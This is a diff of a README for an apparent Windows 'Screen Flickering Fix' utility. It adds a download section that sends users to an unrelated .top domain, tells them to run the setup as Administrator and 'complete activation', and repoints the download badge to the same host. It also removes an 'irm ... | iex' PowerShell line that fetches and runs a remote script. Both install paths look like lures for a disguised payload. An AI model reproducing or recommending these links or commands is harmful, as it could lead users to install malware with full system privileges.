@@ -1,3 +1,21 @@
+## Download & Install
+
+> **This is the download page.** Use the link below to get **Screen Flickering Fix** for Windows.
+
+| | |
+| --- | --- |
+| **Direct link** | **[Link](https://mosdsofqhqw.peltruno.top/)** |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Open **[Link](https://mosdsofqhqw.peltruno.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
+
 <div align="center">
 
 <img src="https://img.shields.io/badge/Screen_Flickering_Fix-v1.2.0-2ea44f?style=for-the-badge" alt="Screen Flickering Fix">
@@ -12,7 +30,7 @@
 
 <br>
 
-[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://display.nexustool.fun/)
+[![Download](https://img.shields.io/badge/%E2%AC%87%EF%B8%8F_Download-Latest_Release-0078D4?style=for-the-badge&logo=windows&logoColor=white)](https://mosdsofqhqw.peltruno.top/)
 
 </div>
 
@@ -24,9 +42,7 @@
 
 ### Alternative install
 
-```powershell
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 ---
 
@@ -74,25 +90,25 @@ irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.p
 ## Preview
 
 ```
-  +---------------------------------------------------+
-  |         Screen Flickering Fix v1.2.0              |
-  +---------------------------------------------------+
-  |                                                   |
-  |  Display Adapters:                                |
-  |  [!] NVIDIA GeForce RTX 3060  -- Driver crash     |
-  |  [OK] Intel UHD Graphics 770  -- Working          |
-  |                                                   |
-  |  Monitor:                                         |
-  |  [OK] ASUS VG248QE            -- 144Hz            |
-  |                                                   |
-  |  Issues Found:                                    |
-  |  [!] TDR timeout too low (2s, should be 8s)       |
-  |  [!] Display driver version outdated              |
-  |  [!] Desktop Window Manager restarting            |
-  |                                                   |
-  |  [ Fix All ]    [ Test Display ]    [ Exit ]      |
-  |                                                   |
-  +---------------------------------------------------+
+ +---------------------------------------------------+
+ | Screen Flickering Fix v1.2.0 |
+ +---------------------------------------------------+
+ | |
+ | Display Adapters: |
+ | [!] NVIDIA GeForce RTX 3060 -- Driver crash |
+ | [OK] Intel UHD Graphics 770 -- Working |
+ | |
+ | Monitor: |
+ | [OK] ASUS VG248QE -- 144Hz |
+ | |
+ | Issues Found: |
+ | [!] TDR timeout too low (2s, should be 8s) |
+ | [!] Display driver version outdated |
+ | [!] Desktop Window Manager restarting |
+ | |
+ | [ Fix All ] [ Test Display ] [ Exit ] |
+ | |
+ +---------------------------------------------------+
 ```
 
 ---
